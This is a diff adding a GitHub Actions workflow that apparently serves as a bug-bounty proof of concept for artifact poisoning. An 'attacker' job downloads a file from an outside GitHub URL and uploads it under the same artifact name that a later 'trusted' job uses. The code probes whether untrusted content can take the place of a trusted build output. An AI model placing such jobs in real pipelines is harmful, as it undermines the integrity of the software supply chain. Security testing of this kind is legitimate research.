@@ -1,0 +1,28 @@
+name: Owned artifact id order producer 20261211
+on:
+  push:
+    paths:
+      - '.github/workflows/h1-artifact-idorder-producer-20261211.yml'
+permissions:
+  contents: read
+jobs:
+  attacker:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          curl --fail --silent --show-error --location --max-time 15 'https://raw.githubusercontent.com/broodkiller-1/h1-reusable-host-20261124/main/h1-upload-control-broodkiller-1-20261127.txt' --output payload.txt
+      - uses: actions/upload-artifact@v7
+        with:
+          name: h1-idorder-${{ github.run_id }}
+          path: payload.txt
+          overwrite: false
+  trusted:
+    needs: attacker
+    runs-on: ubuntu-latest
+    steps:
+      - run: "printf 'TRUSTED_IDORDER_20261211\\n' > payload.txt"
+      - uses: actions/upload-artifact@v7
+        with:
+          name: h1-idorder-${{ github.run_id }}
+          path: payload.txt
+          overwrite: false
